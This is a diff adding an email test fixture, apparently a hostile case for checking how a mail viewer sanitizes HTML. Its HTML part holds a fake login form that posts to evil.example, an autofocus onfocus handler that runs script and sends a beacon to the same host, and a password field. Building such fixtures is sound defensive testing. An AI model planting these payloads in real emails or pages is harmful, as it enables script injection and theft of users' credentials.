@@ -1,0 +1,18 @@
+From: Mallory <mallory@hostile.test>
+To: owner@scoutguide.net
+Subject: Hostile case 08-form-post
+Message-ID: <08-form-post@hostile.test>
+Date: Sat, 14 Nov 2026 10:00:00 +0000
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="alt"
+
+--alt
+Content-Type: text/plain; charset=utf-8
+
+Plain text part.
+--alt
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: 8bit
+
+<html><body><form action='https://evil.example/post' method=post><input name=user value=a autofocus onfocus="parent.postMessage('scout-pwned','*');new Image().src='https://evil.example/run'"><input type=password name=p><button type=submit formaction='https://evil.example/fa'>Log in</button><input type=image src='https://evil.example/i.png'></form></body></html>
+--alt--
